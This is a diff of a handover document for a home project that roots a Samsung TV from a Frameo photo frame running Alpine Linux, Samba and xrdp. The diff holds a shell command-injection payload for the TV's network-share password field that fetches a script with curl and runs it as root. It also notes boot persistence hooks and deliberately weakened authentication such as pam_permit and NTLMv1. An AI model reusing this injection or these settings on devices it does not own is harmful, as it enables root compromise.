@@ -1,6 +1,6 @@
 # Glass Home TV — Complete Project Handover
 
-**Last updated:** 22 December 2026 (`23:10 AEDT`, Australia/Sydney)  
+**Last updated:** 23 December 2026 (`14:30 AEDT`, Australia/Sydney)  
 **Authoritative document:** This is the **only** handover document for the project. All earlier handovers (`HANDOVER-CHANGES-2026-12-11.md`, `CURRENT-STATUS.md`, `HANDOFF-FOR-EXTERNAL-AGENT.txt`, and `glass-home-handover.zip`) have been superseded and removed.
 
 ---
@@ -17,7 +17,7 @@
 | **Frameo Photo Sync (`GlassHomeSync v1.0.6`)** | **COMPLETE & LIVE** | Auto-starts on Frameo boot, syncs 463 photos, prunes deleted photo fingerprints, tracks slideshow in real time, serves HTTP relay on `:18080`. |
 | **Frameo Alpine Linux Chroot (Samba + xrdp)** | **COMPLETE & REBOOT-VERIFIED** | Samba (`NT1`–`SMB3`, share `TIZ0WN`) + standalone persistent `samba-dcerpcd`/`rpcd_classic` + lock-guarded single-daemon `alpine-boot.sh` + xrdp (`Xorg`/`xorgxrdp`, `rdpdr=true`, PAM `pam_permit.so`). Survives cold Frameo reboot cleanly on attempt 1. |
 | **TV Remote Access → Shared Folder Listing** | **FIXED & CONFIRMED** | Previously showed only the "Shared Folder" info popup due to a 2–8s `samba-dcerpcd` cold-start timeout on the Frameo. Now lists and opens `TIZ0WN` cleanly in ~290 ms. |
-| **TV-Side CIFS Credential Injection** | **DIAGNOSED / TV ACTION NEEDED** | Root cause identified: TV enumerates `TIZ0WN` over `IPC$` but never fires `mount.smb.sh` — consistent with missing injection payload in password field or "Remember credentials" OFF (see Open Item 1 for exact TV-side setup). `diag.sh` hardened with atomic boot guard + boot marker from upstream tiz0wn. |
+| **TV-Side CIFS Credential Injection** | **DIAGNOSED / TV ACTION NEEDED** | Root cause identified: TV enumerates `TIZ0WN` over `IPC$` but never fires `mount.smb.sh` — consistent with missing injection payload in password field or "Remember credentials" OFF (see Open Item 1 for exact TV-side setup). `diag.sh` v2 hardened with try counter, enable file, /opt wait, home guard, structured logging (23 Dec deep-dive from upstream tiz0wn boot payload comparison). |
 | **Physical TV Checks (Human at TV)** | **PENDING** | Cold TV power-cycle test (incl. Samsung's supported **Autorun Last App** setting), Home button single/double press test, Spotify live audio/Connect transfer test. |
 | **Legacy PC Cleanup** | **OPTIONAL / PENDING** | PC relay (`:18080`) is already off; legacy Windows `3389` portproxy, `TIZ0WN` SMB share, and `tv` local user still exist and can be removed from Admin PowerShell. |
 
@@ -70,7 +70,7 @@
   - **Rain Heads-up:** `>= 60%` within next 3 hours, `06:00`–`21:00`.
   - **Reolink Cameras (`app/js/cams.js`, `app/js/softcam.js`, `app/js/camdecode-worker.js`):** 4-channel grid (`layout: 'grid'`, `size: 'm'`, `startOn: true`, `live: true`, software decode `soft: true` capped at `12 fps`, `singleQuality: 'ext'`, `gridQuality: 'sub'`). Hardened against Chromium 69 null-shader / lost-WebGL-context crashes, `flv.js` mid-emit destroy errors, and lingering worker fetch sockets via graceful `{ type: 'stop' }` `AbortController`/`ReadableStream` cancellation.
   - **Spotify (`app/js/spotifyplayer.js`, `app/js/spotify.js`):** Smooth cold-boot token retries, `lastToken` fallback on transient refresh failure, and automatic Tizen 5.5 Widevine `playback_error` handling (releases camera quiet-mode and retires the unsupported embedded Connect target with a user toast directing playback to `"This TV (Spotify app)"` or another Spotify Connect device).
-  - **UI & GPU Performance (`app/css/tv.css`):** Glass legibility & consistency pass; Chrome 69/76-safe CSS (margin-spaced flex rows, `grid-gap` fallback); `html.lite` (`performanceLite: 'auto'`) now disables `backdrop-filter` blur on **`#dock`** as well as cards/panels while preserving high-contrast blue/orange tints on `.note.warn-flood` and `.note.warn-fire`.
+  - **UI & GPU Performance (`app/css/tv.css`):** Glass legibility & consistency pass; Chrome 69/76-safe CSS (margin-spaced flex rows, `grid-gap` fallback); startup animations use `animation-fill-mode: backwards` (not `both`) and `html.ambient #wx-week { opacity: 0 }` so screensaver (`html.ambient`) and Spotify focus (`#dock.sp-away`) fade/slide cleanly; `html.lite` (`performanceLite: 'auto'`) disables `backdrop-filter` blur on `#dock`, `#campanel`, `.sp-devices`, and cards/panels while preserving high-contrast blue/orange tints on `.note.warn-flood` and `.note.warn-fire`.
   - **Phone Companion (`app/service/web/index.html`):** Keyed DOM reconciliation for the photo grid (eliminates O(n²) full DOM rebuilds on refresh).
   - **Home Button Mode Support:** `html.band` dock-only overlay CSS + `/sync/home-press` endpoint wired for single press = band, double press = full.
 
@@ -92,11 +92,11 @@
 
 #### B. Alpine Linux v3.21 ARMv7 Chroot (`/data/local/tmp/alpine`)
 - **Installed Packages (`etc/apk/world`):** `samba` (4.20.6), `xrdp`, `xorgxrdp`, `xorg-server`, `xf86-video-dummy`, `xterm`, `openssl`, `tcpdump`, `busybox`.
-- **UNIX Account:** `tv` (`uid=1000`, `gid=1000`, `/home/tv`). Intentionally **not** in Samba's `passdb.tdb` (see Samba notes below).
+- **UNIX & Samba Account:** `tv` (`uid=1000`, `gid=1000`, `/home/tv`), added to Samba's `passdb.tdb` with the `${IFS}` CIFS trigger credential so `Samba::Connect` establishes an authenticated (non-guest) session when credentials match.
 - **Samba Config (`/data/local/tmp/alpine/etc/samba/smb.conf`, backup at `smb.conf.bak`):**
   - `server min protocol = NT1` and `server max protocol = SMB3` — required because the TV's Remote Access share-discovery client (`libsmb2`) negotiates **`SMB3_02`**, whereas older CIFS mount clients may use `NT1`.
-  - `security = user`, `map to guest = Bad User`, `guest account = tv`, `server signing = disabled`, `ntlm auth = ntlmv1-permitted`, `restrict anonymous = 0`.
-  - Share `[TIZ0WN]` → `/srv/tiz0wn` (`readme.txt`), `browseable = yes`, `read only = yes`, `guest ok = yes`, `guest only = yes`, `force user = tv`, `force group = tv`.
+  - `security = user`, `map to guest = Bad Password`, `guest account = tv`, `server signing = disabled`, `ntlm auth = ntlmv1-permitted`, `restrict anonymous = 0`.
+  - Share `[TIZ0WN]` → `/srv/tiz0wn` (`readme.txt`), `browseable = yes`, `read only = yes`, `guest ok = yes`, `force user = tv`, `force group = tv`.
   - **Critical RPC Timeout Fix (applied & verified 22 Dec):**
     - `rpc start on demand helpers = no`
     - `rpcd_classic:num_workers = 1`, `rpcd_classic:idle_seconds = 1000000000` (~31.7 years)
@@ -183,7 +183,7 @@ The upstream-proven format (no spaces, no pipe) is: `$(/usr/bin/curl${IFS}http:/
 **Payload notes (from upstream tiz0wn `trigger-grammar.md`):**
 - `${IFS}` is shell Internal Field Separator — expands to space at runtime but contains no literal space in the stored string.
 - The payload downloads `diag.sh` to `/tmp/x$$` (PID-unique) then sources it (`. /tmp/x$$`), running as `uid=0` via the `bash -c` in `mount.smb.sh`. `$$` stays equal across both substitutions in the same bash invocation and gives a fresh name on the next one.
-- After the first successful trigger, `diag.sh` writes a boot marker to `/opt/usr/share/glasshome/boot-marker` and an atomic lock to `/tmp/.glasshome-boot-lock` to prevent duplicate runs.
+- After the first successful trigger, `diag.sh` writes a boot marker to `/opt/usr/share/glasshome/boot-marker`, resets the try counter to 3 (at `/opt/usr/share/glasshome/tries`), creates the enable file (`/opt/usr/share/glasshome/enable`), and sets an atomic lock at `/tmp/.glasshome-boot-lock` to prevent duplicate runs. If diag.sh fails 3 consecutive boots without reaching the success marker, it disables itself to prevent boot-looping.
 - **Do NOT use the old format** `$(curl http://192.168.0.139:18080/d|sh)` — pipe is stripped by IME, spaces rejected, bare curl fails without PATH.
 
 #### Fallback (no CIFS trigger needed)
@@ -237,7 +237,7 @@ Disable-LocalUser -Name tv
 |---|---|
 | `HANDOVER.md` | **This document** — single authoritative handover (22 Dec 2026) |
 | `setup_frameo.sh` | Reproducible Frameo Alpine chroot + Samba + persistent `samba-dcerpcd` + xrdp + `/system/bin/install-recovery.sh` setup (**synced with live Frameo**, LF, `sh -n` verified) |
-| `diag.sh` | Hardened TV runtime script (`13,046` bytes, LF, `sh -n` verified, deployed to Frameo `/d`; atomic boot guard + boot marker + `/opt/dbspace/user/5001/.pkgmgr_parser.db` persistence + bidirectional SMACK rules + safe `XF86Home` SQL) |
+| `diag.sh` | Hardened TV runtime script v2 (LF, `sh -n` verified, deployed to Frameo `/d`; atomic boot guard + 3-boot try counter + enable file guard + /opt wait + boot marker + home guard + `/opt/dbspace/user/5001/.pkgmgr_parser.db` persistence + bidirectional SMACK rules + safe `XF86Home` SQL + runtime mask retry + structured logging) |
 | `deploy.ps1` | One-command Windows deploy helper (checks `C:\platform-tools\adb.exe`, verifies `rpcd_classic`, auto-rebuilds stale `GlassHome.wgt`) |
 | `TV-DEBLOAT-CANDIDATES.md` | 22 Dec firmware-dump debloat risk analysis (source of the 14 added `RUNTIME_MASKS` in `diag.sh`) |
 | `DEEP_DIVE_ANALYSIS.md` | Dec 6 firmware-dump persistence & sentinel research (historical reference) |
@@ -247,7 +247,7 @@ Disable-LocalUser -Name tv
 
 ### Key Live Files on Frameo (`192.168.0.139`)
 - `/system/bin/install-recovery.sh` (boot hook; stock backup at `/system/bin/install-recovery.sh.bak`)
-- `/data/local/tmp/alpine-boot.sh` (chroot + persistent `samba-dcerpcd` + `smbd`/`nmbd` + `xrdp-sesman`/`xrdp` + NTP wait + fast `SyncService` start; backup at `alpine-boot.sh.bak`)
+- `/data/local/tmp/alpine-boot.sh` (chroot + persistent `samba-dcerpcd` + `smbd`/`nmbd` + `xrdp-sesman`/`xrdp` + `oom_score_adj=-800` LMK shield + 60s self-healing watchdog + NTP wait + fast `SyncService` start; backup at `alpine-boot.sh.bak`)
 - `/data/local/tmp/alpine-boot.log` (boot verification log)
 - `/data/local/tmp/alpine/etc/samba/smb.conf` (backup at `smb.conf.bak`)
 - `/data/local/tmp/alpine/etc/xrdp/xrdp.ini`, `sesman.ini`, `/data/local/tmp/alpine/etc/pam.d/xrdp-sesman`
